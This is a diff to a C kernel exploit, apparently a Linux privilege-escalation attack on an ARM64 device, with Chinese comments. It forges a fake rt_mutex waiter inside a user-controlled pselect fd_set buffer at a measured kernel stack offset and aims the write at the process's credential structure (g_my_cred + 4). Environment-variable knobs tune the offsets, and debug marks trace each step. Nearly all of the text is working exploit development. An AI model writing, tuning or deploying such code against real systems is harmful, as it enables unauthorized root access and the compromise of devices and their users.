@@ -1722,7 +1722,10 @@ static void stamp_waiter(void)
                                       * 保留内核设的 waiter->lock(真锁)/task/prio ⇒ top_waiter 一致性天然成立 */
         long nfds = 64;                    /* size = 8B/组 ⇒ 6 组共 0x30，只写到 bits+0x30 */
         size_t szf = (size_t)(((nfds + 63) / 64) * 8);      /* 8 */
-        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        static unsigned char fs_static[768];          /* ★A485: 静态零初始化，避免 malloc 触发 brk/mmap syscall */
+        unsigned char *fs = fs_static;
+        if ((size_t)szf * 3 > sizeof fs_static) return;
+        { size_t _z; for (_z = 0; _z < szf * 3; _z++) fs[_z] = 0; }
         long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
         uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
         uint64_t target = 0, child = 0;
@@ -2444,7 +2447,10 @@ static void stamp_waiter(void)
     /* 2157/★2190：family/interface 字段已在本函数开头写好，这里不再重复写
      * （重复写会把 STAMP_OFF(W_RIGHT) 的低 2 字节覆盖掉）。 */
     /* â2610: å IP_ADD_MEMBERSHIP å¥ç»ï¼å¦å ip_mc_source() ç´æ¥ -EADDRNOTAVAIL(99) */
-    if (getenv("G12_CLEAN_PS")) {   /* ★A468: pselect 紧凑载体 —— 全部字段落在三块 120B(0x00..0x78) 内
+    if (getenv("G12_CLEAN_PS")) {   /* ★A483: g_task 由 main 在 3698 行才赋值，W 的 stamp 更早 ⇒ 这里必须有 fallback */
+        if (!g_task) g_task = g_text + OFF_INIT_TASK;
+        /* ★A485: rq1(环成立)之后**禁止任何 mark/open/write** —— 它们会阻塞在 mutex 上并撞上悬垂 waiter */
+        /* ★A468: pselect 紧凑载体 —— 全部字段落在三块 120B(0x00..0x78) 内
         * bits=栈基+0x3cd8 ⇒ waiter=bits+0x08(=栈基+0x3ce0，设备实测位置)
         * waiter 0x08..0x58（tree/pi_tree/task/lock/prio/deadline）
         * mirror 0x58..0x78（wait_lock/rb_node/leftmost/owner，**全字段用户可控**） */
@@ -2463,7 +2469,12 @@ static void stamp_waiter(void)
             target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_MC_TASKREL"), NULL, 0);
         else
             target = (uint64_t)g_my_cred + 4ULL;
-        if (!fs || !g_task || !g_stack_base) { if (fs) free(fs); g_w_stamped = 1; __sync_synchronize(); return; }
+        g_ps_bits = bits; g_ps_waiter = waiter; g_ps_lk = lk; g_ps_tgt = target;   /* ★A484: 提前记录，early return 也能看到 */
+        if (!fs || !g_task || !g_stack_base) {
+            { char _b[128]; snprintf(_b, sizeof _b, "ps-early fs=%d task=%llx sb=%llx bits=%llx waiter=%llx lk=%llx",
+                fs ? 1 : 0, (unsigned long long)g_task, (unsigned long long)g_stack_base,
+                (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk); mark(_b); }
+            if (fs) free(fs); g_w_stamped = 1; __sync_synchronize(); return; }
         *(uint64_t *)(fs + 0x08) = (target - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
         *(uint64_t *)(fs + 0x10) = 0;                  /* tree.rb_right */
         *(uint64_t *)(fs + 0x18) = 0;                  /* tree.rb_left  */
@@ -2477,7 +2488,6 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x58) = 0;                  /* mirror.wait_lock */
         *(uint64_t *)(fs + 0x60) = waiter;             /* mirror.waiters.rb_node  = waiter */
         *(uint64_t *)(fs + 0x68) = getenv("G12_PS_L0") ? 0 : waiter;   /* ★A469: leftmost=0 对照 */
-        g_ps_bits = bits; g_ps_waiter = waiter; g_ps_lk = lk; g_ps_tgt = target;
         *(uint64_t *)(fs + 0x70) = (uint64_t)g_task;   /* mirror.owner = g_task (>1) */
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         { int k; for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break; }
@@ -3363,12 +3373,12 @@ static int run_stage(uint64_t pc, uint64_t right)
         g_w_stamped = 1; __sync_synchronize();
         mark("stamp-main-done");
     }
-    if (getenv("G12_PS_MARK")) { char _b[144]; snprintf(_b, sizeof _b,
-        "ps bits=%llx waiter=%llx lk=%llx tgt=%llx ret=%d L0=%d",
-        g_ps_bits, g_ps_waiter, g_ps_lk, g_ps_tgt, g_ps_ret, getenv("G12_PS_L0") ? 1 : 0); mark(_b); }
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs);
         if (getenv("G12_NO_EXIT")) { mark("park:no-exit-stamp"); for (;;) __asm__ __volatile__("yield" ::: "memory"); }
         return 2; }
+    if (getenv("G12_PS_MARK")) { char _b[144]; snprintf(_b, sizeof _b,
+        "ps bits=%llx waiter=%llx lk=%llx tgt=%llx ret=%d L0=%d",
+        g_ps_bits, g_ps_waiter, g_ps_lk, g_ps_tgt, g_ps_ret, getenv("G12_PS_L0") ? 1 : 0); mark(_b); }
     if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发前只需等喷涂完成 */
         if (!waitms(&g_w_stamped, 3000)) mark("fx2-wait-stamped TIMEOUT");
         else mark("fx2-stamped ok");
